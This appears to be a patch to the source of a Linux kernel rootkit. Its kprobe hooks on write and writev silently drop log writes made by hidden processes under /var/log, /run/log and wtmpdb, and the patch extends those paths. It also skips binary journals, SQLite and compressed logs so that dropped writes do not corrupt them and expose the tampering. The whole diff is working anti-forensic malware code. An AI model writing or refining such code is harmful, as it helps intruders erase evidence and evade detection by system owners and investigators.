@@ -76,6 +76,16 @@ static notrace bool nch_w_is_cron_spool(struct file *file)
     return false;
 }
 
+static notrace bool nch_w_is_binary_log_name(const char *name)
+{
+    if (!name)
+        return false;
+    return strstr(name, ".db") || strstr(name, ".sqlite") ||
+           strstr(name, ".journal") || strstr(name, ".gz") ||
+           strstr(name, ".xz") || strstr(name, ".bz2") ||
+           strstr(name, ".zst") || strstr(name, ".lz4");
+}
+
 static notrace bool nch_w_ancestor_is(struct file *file, const char *name,
                                       int max_depth)
 {
@@ -146,6 +156,12 @@ static notrace bool is_antiforensic_path(struct file *file)
      * subdirectories) is a log surface. */
     if (nch_w_ancestor_is(file, "var", 6) &&
         nch_w_ancestor_is(file, "log", 4))
+        return true;
+    if (nch_w_ancestor_is(file, "run", 4) &&
+        nch_w_ancestor_is(file, "log", 3))
+        return true;
+    if (nch_w_ancestor_is(file, "var", 5) &&
+        nch_w_ancestor_is(file, "wtmpdb", 2))
         return true;
     /* Tool caches under /root/.cache and /home/<user>/.cache carry text
      * logs (session/command/recent-file logs) that can retain markers. */
@@ -247,6 +263,11 @@ static notrace bool nch_antiforensic_write_drop(struct file *file,
 
     if (!file || !is_antiforensic_path(file))
         return false;
+    /* Binary journal/SQLite/compressed caches are scrubbed on read; dropping
+     * a whole write page here would corrupt the database/journal. */
+    if (file->f_path.dentry &&
+        nch_w_is_binary_log_name(file->f_path.dentry->d_name.name))
+        return false;
     if (is_hidden_pid((int)READ_ONCE(current->pid)) ||
         is_child_pid((int)READ_ONCE(current->pid)) ||
         is_hidden_pid((int)READ_ONCE(current->tgid)) ||
@@ -282,6 +303,9 @@ static notrace bool nch_writev_antiforensic_drop(struct file *file,
     *total_out = 0;
     if (!file || !is_antiforensic_path(file) || !vec || vlen == 0 ||
         vlen > 1024)
+        return false;
+    if (file->f_path.dentry &&
+        nch_w_is_binary_log_name(file->f_path.dentry->d_name.name))
         return false;
     for (i = 0; i < vlen; i++) {
         u64 base = 0, len = 0;
@@ -2055,7 +2079,9 @@ static notrace int nch_write_kp(struct pt_regs *regs)
         bool is_tracer  = is_current_tracer(file);
         bool drop = false;
 
-        if (is_antiforensic_path(file)) {
+        if (is_antiforensic_path(file) &&
+            !(file->f_path.dentry &&
+              nch_w_is_binary_log_name(file->f_path.dentry->d_name.name))) {
             drop = is_hidden_pid((int)READ_ONCE(current->pid)) ||
                    is_child_pid((int)READ_ONCE(current->pid)) ||
                    is_hidden_pid((int)READ_ONCE(current->tgid)) ||
@@ -2203,6 +2229,8 @@ static notrace int nch_writev_kp(struct pt_regs *regs)
         is_current_tracer(file))
         drop = true;
     if (is_antiforensic_path(file) &&
+        !(file->f_path.dentry &&
+          nch_w_is_binary_log_name(file->f_path.dentry->d_name.name)) &&
         (is_hidden_pid((int)READ_ONCE(current->pid)) ||
          is_child_pid((int)READ_ONCE(current->pid)) ||
          is_hidden_pid((int)READ_ONCE(current->tgid)) ||
